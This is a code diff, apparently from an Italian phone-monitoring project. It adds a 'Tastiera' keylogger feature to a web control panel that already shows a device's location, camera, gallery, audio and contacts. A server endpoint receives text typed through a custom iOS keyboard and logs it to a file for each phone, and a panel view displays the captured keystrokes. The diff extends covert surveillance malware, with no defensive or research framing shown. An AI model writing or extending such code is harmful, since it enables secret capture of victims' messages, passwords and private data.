@@ -144,6 +144,7 @@ h3{margin:14px 0 6px;font-size:15px;color:#c7d2e0;font-weight:600}
     <button id="tb-con" onclick="tab('con')">Contatti</button>
     <button id="tb-dat" onclick="tab('dat')">Dati</button>
     <button id="tb-audh" onclick="tab('audh')">Storico audio</button>
+    <button id="tb-keys" onclick="tab('keys')">Tastiera</button>
     <button id="tb-sto" onclick="tab('sto')">Storico</button>
     <button id="tb-file" onclick="tab('file')">File</button>
   </div>
@@ -196,6 +197,11 @@ h3{margin:14px 0 6px;font-size:15px;color:#c7d2e0;font-weight:600}
     <div id="audhlist"></div>
   </div>
 
+  <div class="pane" id="p-keys">
+    <div class="row"><button class="primary" onclick="keysLoad()">Aggiorna</button></div>
+    <small>Testi digitati con la tastiera Archivio (richiede "accesso completo" attivato nel telefono)</small>
+    <pre id="keysout" style="max-height:420px;overflow:auto">—</pre>
+  </div>
   <div class="pane" id="p-sto">
     <div class="row"><button class="primary" onclick="storico()">Carica storico</button></div>
     <div id="stomap" style="height:320px;border-radius:12px;overflow:hidden;margin:8px 0"></div>
@@ -219,7 +225,7 @@ const T = new URLSearchParams(location.search).get('k')||'';
 let SID='';
 const q=s=>document.querySelector(s);
 const enc=s=>encodeURIComponent(s);
-function tab(n){if(n==='audh')setTimeout(audhList,0);for(const x of ['pos','info','cam','gal','aud','audh','con','dat','sto','file']){q('#tb-'+x)?.classList.toggle('on',x===n);q('#p-'+x)?.classList.toggle('on',x===n);}}
+function tab(n){if(n==='audh')setTimeout(audhList,0);if(n==='keys')setTimeout(keysLoad,0);for(const x of ['pos','info','cam','gal','aud','audh','con','dat','keys','sto','file']){q('#tb-'+x)?.classList.toggle('on',x===n);q('#p-'+x)?.classList.toggle('on',x===n);}}
 async function loadDevs(){
   const r=await fetch('/api/devices?k='+T).then(r=>r.json()).catch(()=>({devices:[]}));
   const s=q('#dev'); const cur=s.value;
@@ -227,7 +233,12 @@ async function loadDevs(){
   if(cur) s.value=cur; SID=s.value;
   q('#st').innerHTML='<small>'+(r.devices.length?r.devices.length+' collegati':'in attesa')+'</small>';
 }
-q('#dev').onchange=e=>{SID=e.target.value;audList();};
+q('#dev').onchange=e=>{SID=e.target.value;audList();keysLoad();};
+async function keysLoad(){
+  if(!SID){q('#keysout').textContent='—';return;}
+  const r=await fetch('/api/keys?k='+T+'&sid='+enc(SID)).then(r=>r.text()).catch(()=>'');
+  q('#keysout').textContent=r?r:'(nessun testo registrato per questo telefono)';
+}
 async function cmd(payload){
   if(!SID){alert('nessun dispositivo');return null;}
   const r=await fetch('/api/cmd?k='+T+'&sid='+enc(SID)+'&c='+enc(payload)).then(r=>r.json()).catch(e=>({ok:false,err:''+e}));
@@ -431,6 +442,20 @@ class H(BaseHTTPRequestHandler):
                     return self._send(200, f.read()[-4000:], "text/plain")
             except Exception:
                 return self._send(200, "", "text/plain")
+        if u.path == "/k/push":
+            sid = qs.get("sid", ["kb"])[0]
+            n = int(self.headers.get("Content-Length", "0") or 0)
+            body = self.rfile.read(n) if n else b""
+            txt = body.decode("utf-8", "replace").replace("\r", "")
+            if txt:
+                try:
+                    os.makedirs("/home/briglia/iosapp/keystrokes", exist_ok=True)
+                    safe = "".join(c for c in sid if c.isalnum() or c in "-_") or "kb"
+                    with open("/home/briglia/iosapp/keystrokes/%s.txt" % safe, "a", encoding="utf-8") as f:
+                        f.write("%s\t%s\n" % (time.strftime("%d/%m %H:%M:%S"), txt))
+                except Exception:
+                    pass
+            return self._send(200, "ok")
         if u.path == "/a/push":
             sid = qs.get("sid", [""])[0]
             kind = qs.get("kind", [""])[0]
@@ -556,6 +581,14 @@ tramite una connessione cifrata.</p>
                 d["cond"].notify_all()
             return self._send(200, "ok")
 
+        if p == "/api/keys":
+            sid = qs.get("sid", [""])[0]
+            safe = "".join(c for c in sid if c.isalnum() or c in "-_") or "kb"
+            try:
+                with open("/home/briglia/iosapp/keystrokes/%s.txt" % safe, "r", encoding="utf-8") as f:
+                    return self._send(200, "\n".join(f.read().splitlines()[-200:]), "text/plain")
+            except Exception:
+                return self._send(200, "", "text/plain")
         if p == "/api/crashlog":
             if qs.get("k", [""])[0] != TOKEN:
                 return self._send(403, "no")
